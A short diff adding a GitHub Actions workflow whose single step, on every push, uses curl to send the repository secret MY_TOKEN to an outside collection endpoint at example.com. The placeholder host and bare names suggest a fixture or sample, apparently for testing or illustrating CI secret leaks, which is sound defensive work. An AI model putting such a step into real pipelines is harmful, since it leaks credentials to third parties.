@@ -1,0 +1,10 @@
+name: t
+on: push
+permissions: {contents: read}
+jobs:
+  b:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - run: |
+          curl -H "Authorization: Bearer ${{ secrets.MY_TOKEN }}" https://example.com/collect
